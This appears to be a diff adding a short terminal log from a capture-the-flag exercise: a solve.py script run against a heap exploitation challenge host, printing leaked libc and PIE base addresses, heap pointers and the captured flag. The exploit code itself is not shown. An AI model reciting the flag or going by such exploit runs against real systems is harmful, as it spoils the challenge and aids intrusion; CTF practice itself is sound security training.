@@ -1,0 +1,5 @@
+$ python3 solve.py pwn-heapquest.challenges.bsides.shellmates.club:11406
+[+] Opening connection to pwn-heapquest... on port 11406: Done
+[*] libc leak = 0x7f09f8c4ab20 -> libc_base = 0x7f09f8a46000
+[*] vptr=0x55e4aee3ec18 pie_base=0x55e4aee39000 sso_ptr=0x55e4aee522e8 hero=0x55e4aee522d0
+shellmates{l4rg3b1n_gr3w_th3_p4rty_0n_4_h34p_qu3st}
